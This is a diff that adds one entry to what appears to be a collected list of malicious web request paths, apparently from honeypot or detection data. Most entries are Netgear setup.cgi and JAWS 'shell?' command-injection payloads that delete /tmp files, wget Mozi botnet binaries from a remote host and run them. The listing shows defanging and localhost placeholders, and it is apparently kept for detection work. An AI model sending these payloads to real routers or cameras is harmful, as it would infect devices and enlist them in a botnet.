@@ -6928,6 +6928,7 @@ setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm_DEFANGED+/tmp/*;wget+http://1
 setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm_DEFANGED+/tmp/*;wget+http://127.0.0.1:58742/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1
 setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm_DEFANGED+/tmp/*;wget+http://127.0.0.1:60998/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1
 shared/config/config.js?v=18e6211129bdf844
+shell?cd+/tmp;rm_DEFANGED+*;wget+127.0.0.1/jaws;sh+/tmp/jaws
 shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:37019/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws
 shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:39791/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws
 shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:40675/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws
